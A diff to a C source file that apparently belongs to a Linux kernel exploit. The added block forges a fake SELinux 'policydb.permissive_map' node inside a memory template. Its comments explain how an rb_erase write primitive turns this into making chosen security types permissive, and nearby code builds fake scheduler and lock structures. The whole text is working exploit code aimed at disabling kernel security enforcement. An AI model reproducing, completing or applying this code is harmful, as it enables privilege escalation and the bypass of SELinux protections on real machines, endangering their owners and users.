@@ -1526,6 +1526,31 @@ static void r6_compact_tpl_init(uint8_t tpl[0xA00], uint64_t S)
 	put32(tpl + 0x148, 90);		/* normal_prio */
 	put64(tpl + 0x150, S + 0x700);	/* sched_class sentinel PRV */
 
+#ifdef GL_CHAIN_ROUTE_A_PERMISSIVE
+	/* A2: forged policydb.permissive_map node at S+GL_PERM_NODE_OFF.
+	 * maps[0] is left 0 on purpose: W1's rb_erase collateral store writes
+	 * parent->rb_right (node+8) with &policydb.permissive_map.node, because
+	 * parent->rb_left (node+16 = maps[1]) never equals the forged waiter
+	 * pointer.  maps[1] is what makes the wanted types permissive. */
+	_Static_assert(GL_PERM_NODE_OFF >= 0x160 + GL_PAIR_COUNT * 0x80,
+		       "A2 node overlaps the fake pair area");
+	_Static_assert(GL_PERM_NODE_OFF >= 0x720,
+		       "A2 node overlaps the PRV / bootid-restore area");
+	_Static_assert(GL_PERM_NODE_OFF + 64 <= 0xA00,
+		       "A2 node does not fit in the 0xA00 template");
+	_Static_assert(GL_PERM_VALUE_OFF >= 0x720 &&
+		       GL_PERM_VALUE_OFF + 0x18 <= 0xA00,
+		       "A2 value target (+8/+16) outside free template space");
+	{
+		uint8_t *n = tpl + GL_PERM_NODE_OFF;
+		memset(n, 0, 64);
+		put64(n + 0x00, 0);			/* next = NULL */
+		put64(n + 0x08, 0);			/* maps[0]: overwritten by W1 */
+		put64(n + 0x10, GL_PERM_MAPS1);		/* maps[1] */
+		put32(n + 0x38, GL_PERM_STARTBIT);	/* startbit */
+	}
+#endif
+
 	for (int i = 0; i < GL_PAIR_COUNT; i++) {
 		size_t off = 0x160 + (size_t)i * 0x80;
 		uint8_t *lk = tpl + off;
